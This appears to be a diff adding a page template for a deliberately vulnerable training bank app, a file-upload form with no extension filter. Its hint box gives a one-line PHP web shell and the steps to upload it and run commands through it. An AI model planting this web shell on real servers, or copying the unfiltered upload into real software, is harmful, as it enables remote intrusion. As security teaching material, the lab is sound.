@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8"/>
+<title>VulnBank — File Upload</title>
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Inter:wght@400;600;700&display=swap" rel="stylesheet"/>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box;}
+  body{background:#0a0f1a;color:#e0e6f0;font-family:'Inter',sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center;}
+  .box{background:#111827;border:1px solid #1e2d45;border-radius:16px;padding:48px 40px;width:100%;max-width:480px;box-shadow:0 0 40px rgba(255,60,60,0.1);}
+  .logo{font-family:'Share Tech Mono',monospace;color:#ff3c3c;font-size:1.2rem;text-align:center;margin-bottom:6px;}
+  .subtitle{text-align:center;color:#6b7280;font-size:.78rem;margin-bottom:28px;font-family:'Share Tech Mono',monospace;}
+  .dropzone{border:2px dashed #1e2d45;border-radius:10px;padding:32px;text-align:center;cursor:pointer;transition:border-color .2s;margin-bottom:20px;}
+  .dropzone:hover{border-color:#ff3c3c;}
+  .dropzone p{color:#6b7280;font-size:.85rem;}
+  input[type=file]{display:none;}
+  label.file-label{display:block;background:#0d1526;border:1px solid #1e2d45;border-radius:8px;padding:12px 20px;text-align:center;cursor:pointer;color:#7ec8e3;font-size:.9rem;margin-bottom:16px;transition:border-color .2s;}
+  label.file-label:hover{border-color:#3b82f6;}
+  .hint{background:#0a1a2a;border:1px solid #3b82f633;border-radius:8px;padding:12px;font-family:'Share Tech Mono',monospace;font-size:.73rem;color:#60a5fa;margin-bottom:20px;}
+  .hint strong{color:#3b82f6;}
+  .btn{width:100%;padding:14px;background:#ff3c3c;color:#fff;border:none;border-radius:8px;font-size:1rem;font-weight:600;cursor:pointer;transition:background .2s;}
+  .btn:hover{background:#cc2020;}
+  .success{background:#0a1a0a;border:1px solid #22c55e;border-radius:8px;padding:14px;margin-top:20px;color:#4ade80;font-family:'Share Tech Mono',monospace;font-size:.8rem;}
+  .back{text-align:center;margin-top:16px;font-size:.8rem;}
+  .back a{color:#7ec8e3;text-decoration:none;}
+  #selected-name{margin-top:8px;font-size:.8rem;color:#9ca3af;text-align:center;}
+</style>
+</head>
+<body>
+<div class="box">
+  <div class="logo">📁 File Upload — RCE Demo</div>
+  <div class="subtitle">[ VULNERABLE — NO EXTENSION FILTER ]</div>
+  <form method="POST" enctype="multipart/form-data" action="/upload">
+    <div class="dropzone" onclick="document.getElementById('fileInput').click()">
+      <p>Click to choose a file<br/><span style="font-size:.7rem;color:#374151">ANY file type accepted (that's the vulnerability!)</span></p>
+    </div>
+    <label class="file-label" for="fileInput">📎 Browse File</label>
+    <input type="file" id="fileInput" name="file" onchange="document.getElementById('selected-name').textContent='Selected: '+this.files[0].name"/>
+    <div id="selected-name"></div>
+    <div class="hint">
+      <strong>🔴 RCE Attack Demo:</strong><br>
+      1. Create a file called <strong>shell.php</strong><br>
+      2. Content: <strong>&lt;?php echo shell_exec($_GET['cmd']); ?&gt;</strong><br>
+      3. Upload it → visit <strong>/uploads/shell.php?cmd=id</strong><br>
+      → Remote code execution achieved! (MITRE T1190)
+    </div>
+    <button class="btn" type="submit">Upload File →</button>
+  </form>
+  {% if message %}
+  <div class="success">
+    ✅ {{ message }}<br/>
+    {% if uploaded_url %}<a href="{{ uploaded_url }}" style="color:#4ade80;">→ View Uploaded File</a>{% endif %}
+  </div>
+  {% endif %}
+  <div class="back"><a href="/">← Back to Home</a> · <a href="/dashboard">Dashboard</a></div>
+</div>
+</body>
+</html>
